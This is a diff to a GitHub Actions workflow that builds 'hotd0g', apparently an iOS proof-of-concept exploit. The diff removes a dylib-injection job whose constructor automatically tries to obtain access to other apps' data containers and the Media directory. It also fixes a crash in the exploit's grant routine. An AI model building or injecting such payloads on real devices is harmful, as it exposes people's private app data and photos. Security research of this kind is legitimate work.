@@ -1,8 +1,9 @@
-name: Build hotd0g (unsigned IPA + injectable dylib)
+name: Build hotd0g (unsigned IPA)
 
-# Manual run only. Put this file at .github/workflows/build-hotd0g.yml
-# in YOUR fork of lostfnm/hotd0g, and injector/Hotd0gEntry.m at
-# injector/Hotd0gEntry.m in the same fork. See ../04_NO_MAC.md.
+# Manual run only. Path B (dylib injection) removed by request - only
+# Path A (xcodebuild IPA) and Path A2 (manual swiftc IPA) remain.
+# Put this file at .github/workflows/build-hotd0g.yml in YOUR fork
+# of lostfnm/hotd0g. See ../04_NO_MAC.md.
 
 on:
   workflow_dispatch:
@@ -101,7 +102,30 @@ jobs:
               -e 's/$(PRODUCT_NAME)/hotd0g/g' \
               -e 's/$(MARKETING_VERSION)/1.0/g' \
               -e 's/$(CURRENT_PROJECT_VERSION)/1/g' \
+              -e 's/$(DEVELOPMENT_LANGUAGE)/en/g' \
+              -e 's/$(PRODUCT_BUNDLE_PACKAGE_TYPE)/com.apple.product-type.application/g' \
               poc/hotd0g/Info.plist > "$APP/Info.plist"
+          # FIX (crash analysis of *.ips 151739/151742/151753/151808):
+          # Passing Hotd0gShim.m through swiftc made clang compile it with
+          # the MacOSX sysroot ("warning: using sysroot for 'MacOSX' but
+          # targeting 'iPhone'") and the resulting binary did NOT retain
+          # the NSXPC proxy / autoreleased strings on assignment
+          # (plain `str` store to the gProxy global, vs Xcode build's
+          # objc_retainAutoreleasedReturnValue + storeStrong). On device
+          # that dangling proxy/strings crashed in hd_grant (called via
+          # FPCarrier) at Reach-containers.
+          # Fix: compile the shim separately with clang against the
+          # iPhoneOS SDK (correct headers/ARC annotations), then link
+          # the .o through swiftc. Path A (xcodebuild) was never affected.
+          xcrun -sdk iphoneos clang \
+            -arch arm64 \
+            -target arm64-apple-ios16.0 \
+            -isysroot "$SDK" \
+            -fobjc-arc \
+            -O2 \
+            -Ipoc/hotd0g \
+            -c poc/hotd0g/Hotd0gShim.m \
+            -o "$RUNNER_TEMP/Hotd0gShim.o"
           swiftc \
             -sdk "$SDK" \
             -target arm64-apple-ios16.0 \
@@ -109,10 +133,12 @@ jobs:
             -O \
             -import-objc-header poc/hotd0g/Bridging-Header.h \
             -Xcc -fobjc-arc \
+            -Xcc -isysroot \
+            -Xcc "$SDK" \
             -Xcc -Ipoc/hotd0g \
             poc/hotd0g/Hotd0gApp.swift \
             poc/hotd0g/ContentView.swift \
-            poc/hotd0g/Hotd0gShim.m \
+            "$RUNNER_TEMP/Hotd0gShim.o" \
             -framework Foundation \
             -framework UIKit \
             -framework SwiftUI \
@@ -128,65 +154,4 @@ jobs:
         with:
           name: hotd0g-manual-unsigned-ipa
           path: hotd0g-manual-unsigned.ipa
-          if-no-files-found: error
-
-  build-dylib:
-    name: libhotd0g.dylib (Path B, injection)
-    runs-on: macos-latest
-    steps:
-      - uses: actions/checkout@v4
-
-      # Fix for log 133731956413 Path B:
-      #   clang: error: no such file or directory: 'injector/Hotd0gEntry.m'
-      # The file was not uploaded to the fork. Generate it here if missing
-      # so uploading only this workflow file is enough. If you DID upload
-      # injector/Hotd0gEntry.m, your copy wins and this step is a no-op.
-      - name: Ensure injector/Hotd0gEntry.m exists
-        run: |
-          if [ ! -f injector/Hotd0gEntry.m ]; then
-            echo "injector/Hotd0gEntry.m missing in fork - generating bundled copy"
-            mkdir -p injector
-            cat > injector/Hotd0gEntry.m <<'EOF'
-          #import <Foundation/Foundation.h>
-          #import "Hotd0gShim.h"
-          static void HDWriteResults(NSDictionary *results) {
-              NSError *jsonErr = nil;
-              NSData *json = [NSJSONSerialization dataWithJSONObject:results options:NSJSONWritingPrettyPrinted error:&jsonErr];
-              NSString *text = json ? [[NSString alloc] initWithData:json encoding:NSUTF8StringEncoding] : [results description];
-              NSLog(@"[hotd0g-injected] %@", text);
-              NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-              NSString *out = [docs stringByAppendingPathComponent:@"hotd0g_result.txt"];
-              [text writeToFile:out atomically:YES encoding:NSUTF8StringEncoding error:nil];
-              NSLog(@"[hotd0g-injected] wrote %@", out);
-          }
-          __attribute__((constructor)) static void HDEntryInit(void) {
-              dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2.0 * NSEC_PER_SEC)), dispatch_get_global_queue(QOS_CLASS_DEFAULT, 0), ^{
-                  NSMutableDictionary *results = [NSMutableDictionary dictionary];
-                  results[@"identity"] = hd_identity();
-                  results[@"connect"] = hd_connect();
-                  results[@"containers"] = hd_photos_grant(@"/private/var/mobile/Containers/Data/Application");
-                  results[@"media"] = hd_photos_grant(@"/private/var/mobile/Media");
-                  HDWriteResults(results);
-              });
-          }
-          EOF
-          fi
-          ls -lh injector/Hotd0gEntry.m poc/hotd0g/Hotd0gShim.h poc/hotd0g/Hotd0gShim.m
-
-      - name: Compile injectable dylib (no project file needed -> works on older Xcode too)
-        run: |
-          SDK=$(xcrun -sdk iphoneos --show-sdk-path)
-          xcrun -sdk iphoneos clang -arch arm64 -dynamiclib -O2 -fobjc-arc \
-            -isysroot "$SDK" \
-            -install_name @executable_path/Frameworks/libhotd0g.dylib \
-            injector/Hotd0gEntry.m poc/hotd0g/Hotd0gShim.m \
-            -I poc/hotd0g \
-            -framework Foundation -framework FileProvider \
-            -o libhotd0g.dylib
-          ls -lh libhotd0g.dylib
-
-      - uses: actions/upload-artifact@v4
-        with:
-          name: libhotd0g-dylib
-          path: libhotd0g.dylib
           if-no-files-found: error
